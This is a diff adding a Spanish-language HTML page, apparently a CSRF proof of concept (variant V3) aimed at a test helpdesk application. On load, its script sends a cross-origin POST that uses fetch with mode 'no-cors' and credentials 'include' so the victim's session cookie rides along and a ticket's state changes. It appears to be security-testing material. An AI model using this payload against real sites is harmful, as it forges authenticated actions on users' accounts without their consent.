@@ -1,0 +1,40 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>CSRF V3 - fetch no-cors con credenciales</title>
+</head>
+<body>
+<h1>V3: fetch "no-cors" con credentials:"include"</h1>
+<p>
+  Dispara un <code>fetch</code> de JavaScript contra el endpoint legítimo
+  con <code>mode:"no-cors"</code> y <code>credentials:"include"</code>, para
+  que el navegador adjunte la cookie de sesión aunque el origen sea distinto.
+  Con <code>mode:"no-cors"</code> la página atacante NO puede leer la
+  respuesta (es opaca), pero la petición sale igualmente y, si el servidor
+  no exige comprobación CSRF, el efecto (cambio de estado) ocurre igual. La
+  verificación de éxito se hace consultando después el estado del ticket en
+  la propia app, no desde esta página.
+</p>
+<p id="info"></p>
+<script>
+  (function () {
+    var qs = new URLSearchParams(window.location.search);
+    var id = (qs.get("id") || "2").replace(/[^0-9]/g, "") || "2";
+    var estadoRaw = qs.get("estado") || "cerrado";
+    var estado = (estadoRaw === "abierto") ? "abierto" : "cerrado";
+    var url = "https://helpdesk.test:8443/tickets/" + id + "/estado/";
+    document.getElementById("info").textContent =
+      "Objetivo: ticket id=" + id + " -> estado=" + estado + " en " + url +
+      " (respuesta opaca, no legible desde esta página)";
+    fetch(url, {
+      method: "POST",
+      mode: "no-cors",
+      credentials: "include",
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: "estado=" + encodeURIComponent(estado)
+    });
+  })();
+</script>
+</body>
+</html>
